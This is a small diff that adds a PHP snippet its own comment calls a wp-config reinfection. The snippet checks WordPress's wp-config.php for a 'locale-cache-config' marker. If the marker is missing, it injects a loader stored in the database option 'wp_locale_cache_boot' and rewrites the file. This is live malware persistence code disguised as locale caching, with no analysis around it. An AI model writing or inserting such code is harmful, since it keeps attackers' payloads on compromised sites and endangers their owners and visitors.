@@ -1,0 +1,7 @@
+<?php
+// The October wp-config reinfection: read wp-config.php, splice the stored loader in, write it back.
+$cfg = file_get_contents(ABSPATH . "wp-config.php");
+if (strpos($cfg, "locale-cache-config") === false) {
+  $cfg = str_replace("<?php", "<?php\n// locale-cache-config\n" . get_option("wp_locale_cache_boot") . "\n", $cfg);
+  file_put_contents(ABSPATH . "wp-config.php", $cfg);
+}
